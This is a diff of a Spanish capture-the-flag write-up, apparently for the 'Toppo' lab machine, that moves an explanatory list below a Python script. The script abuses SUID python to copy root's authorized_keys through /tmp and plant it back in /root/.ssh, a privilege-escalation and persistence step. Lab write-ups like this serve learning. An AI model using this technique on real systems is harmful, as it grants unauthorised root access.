@@ -113,16 +113,12 @@ Encontramos que python se en encuentra en modo SUID. Como la maquina de destino 
 
 Ahora vamos a crear un pequeño script:
 
-* Comprobar si el directorio /root/.ssh existe
-* Copiara el fichero  /root/.ssh/authorized_keys al /tmp
-* Copiara el fichero /tmp/authorized_keys al directorio /root
-
-   ted@Toppo:~$ cat copy_key 
-   import os
-   from shutil import copyfile
-   from sys import exit
-      original =  '/root/.ssh/authorized_keys' 
-  	bckoriginal = '/tmp/authorized_keys'
+	ted@Toppo:~$ cat copy_key 
+	import os
+	from shutil import copyfile
+	from sys import exit
+	original = '/root/.ssh/authorized_keys' 
+	bckoriginal = '/tmp/authorized_keys'
 	source = '/tmp/authorized_keys'
 	target = '/root/.ssh/authorized_keys'
 	#Create folder if not exist
@@ -139,6 +135,13 @@ Ahora vamos a crear un pequeño script:
 	except:
 		print("Unexpected error:", sys.exc_info())
 		exit(1)
+
+Básicamente lo que haremos es lo siguiente:
+
+* Comprobar si el directorio /root/.ssh existe
+* Copiara el fichero  /root/.ssh/authorized_keys al /tmp
+* Copiara el fichero /tmp/authorized_keys al directorio /root
+
 
 Ejecutamos el script:
 
